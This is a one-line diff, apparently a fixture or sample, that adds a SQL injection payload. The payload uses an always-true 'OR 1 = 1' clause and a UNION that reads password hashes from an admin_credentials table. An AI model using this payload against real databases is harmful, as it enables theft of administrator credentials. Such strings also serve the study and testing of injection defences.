@@ -1,0 +1,1 @@
+SELECT id, username FROM accounts WHERE username = '' OR 1 = 1 UNION ALL SELECT id, password_hash FROM admin_credentials;
